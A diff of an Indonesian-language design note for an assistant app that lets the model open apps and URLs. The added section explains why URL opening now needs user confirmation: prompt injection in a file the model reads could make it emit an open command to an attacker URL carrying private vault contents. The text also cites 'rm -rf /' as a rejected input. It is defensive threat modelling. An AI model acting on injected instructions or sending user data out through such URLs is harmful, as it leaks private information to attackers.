@@ -39,7 +39,7 @@ yang dijalankan Claude selama sesi pengembangan). Cek dengan
 ## Menguji
 
 ```powershell
-.\.venv\Scripts\python.exe -m pytest              # 256 tes, semua harus lulus
+.\.venv\Scripts\python.exe -m pytest              # 268 tes, semua harus lulus
 .\.venv\Scripts\python.exe -m pytest -m "not jaringan"   # tanpa internet
 ```
 
@@ -154,6 +154,19 @@ menjalankan. Batas keamanannya: model hanya menyebut **kunci** dari daftar
 jadi `[BUKA rm -rf /]` cuma menghasilkan "nama tidak dikenal". Peluncurannya
 memakai daftar argumen tanpa `shell=True`, jadi tidak ada jalur injeksi.
 Diverifikasi dengan Claude sungguhan 2026-09-08.
+
+**URL SELALU dikonfirmasi, aplikasi tidak.** Bedanya bukan kenyamanan.
+Nama aplikasi dibatasi daftar putih, tapi alamat URL sepenuhnya ditentukan
+model — dan alamat bisa MEMBAWA DATA KELUAR. Model masih punya `Read`, dan
+`main.py` menyisipkan isi vault pribadi ke tiap prompt, jadi suntikan
+perintah di berkas mana pun yang dibaca model bisa jadi
+`[BUKA https://penyerang/?data=<isi vault>]` — dan penandanya sudah dibuang
+sebelum diucapkan, jadi tidak ada tanda apa pun. Dialog `/izin` yang sudah
+ada dipakai ulang untuk ini (lewat `Tampilan.tanya_buka`), menampilkan URL
+lengkapnya. **Tidak ada cara bertanya berarti tidak dibuka.** Ini merevisi
+keputusan awal "URL bebas tanpa dialog", yang dibuat dengan alasan keliru
+bahwa sandbox browser sudah cukup — sandbox browser tidak menahan
+pengiriman data lewat alamatnya.
 
 **Nilai di `[aplikasi]` harus pakai garis miring depan.** `_simpan()` menulis
 nilainya sebagai string TOML biasa, dan backslash mentah di situ membuat
